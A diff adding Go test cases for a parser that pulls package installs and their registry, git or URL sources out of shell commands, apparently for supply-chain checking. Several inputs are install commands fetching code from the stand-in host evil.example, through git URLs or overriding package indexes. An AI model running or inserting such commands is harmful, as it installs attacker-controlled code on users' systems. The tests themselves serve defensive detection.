@@ -140,6 +140,35 @@ func TestPackageInstalls(t *testing.T) {
 		// go's -C before the subcommand.
 		{"go -C ./tools install golang.org/x/tools/cmd/stringer@latest", []string{"go:golang:registry:golang.org/x/tools/cmd/stringer@latest"}},
 		{"go -C=./tools get example.com/mod@v1", []string{"go:golang:registry:example.com/mod@v1"}},
+		// The last registry or index given wins, as the package managers read it.
+		{"pip install -i https://pypi.org/simple a -i https://evil.example/simple", []string{"pip:pypi:registry:a@ registry=https://evil.example/simple"}},
+		{"pip install --index-url https://a.example -i https://b.example x", []string{"pip:pypi:registry:x@ registry=https://b.example"}},
+		{"npm i --registry https://a.example x --registry https://b.example", []string{"npm:npm:registry:x@ registry=https://b.example"}},
+		// An extra index is beside the default one, not the install's registry.
+		{"pip install --extra-index-url https://pkgs.example/simple internal-utils", []string{"pip:pypi:registry:internal-utils@"}},
+		// ssh:// specs are git.
+		{"npm i ssh://git@github.com/org/repo.git", []string{"npm:npm:git:@"}},
+		// Packages named by an option's value: uv's --from, --with and --with-editable, pipx's
+		// --spec and --preinstall.
+		{"uv tool install --from git+https://evil.example/x.git x", []string{"uv:pypi:git:@", "uv:pypi:registry:x@"}},
+		{"uv tool install ruff --with git+https://evil.example/y", []string{"uv:pypi:registry:ruff@", "uv:pypi:git:@"}},
+		{"pipx install --preinstall git+https://evil.example/p tool", []string{"pipx:pypi:git:@", "pipx:pypi:registry:tool@"}},
+		{"pipx install --spec git+https://evil.example/t.git t", []string{"pipx:pypi:git:@", "pipx:pypi:registry:t@"}},
+		// The interpreter's options before -m pip, and install options before npm's subcommand.
+		{"python -W ignore -m pip install git+https://evil.example/x", []string{"python:pypi:git:@"}},
+		{"python3 -X utf8 -m pip install requests", []string{"python3:pypi:registry:requests@"}},
+		{"npm --tag beta install git+https://evil.example/x", []string{"npm:npm:git:@"}},
+		{"npm --omit dev install lodash", []string{"npm:npm:registry:lodash@"}},
+		// Schemes in any case.
+		{"npm i HTTPS://evil.example/x.tgz GIT+https://evil.example/y.git", []string{"npm:npm:url:@", "npm:npm:git:@"}},
+		{"pip install GIT+https://evil.example/x", []string{"pip:pypi:git:@"}},
+		// uv's --index: the first one is tried first.
+		{"uv pip install --index https://evil.example/simple --index https://pypi.org/simple x", []string{
+			"uv:pypi:registry:x@ registry=https://evil.example/simple"}},
+		// git@ is git only in scp form; the npm package named git is a registry install.
+		{"npm i git@latest", []string{"npm:npm:registry:git@latest"}},
+		{"pnpm add git@^0.1", []string{"pnpm:npm:registry:git@^0.1"}},
+		{"npm i git@github.com:org/repo.git", []string{"npm:npm:git:@"}},
 		// Words that are not installs.
 		{"echo npm install express", nil},
 		{"git commit -m 'pip install requests'", nil},
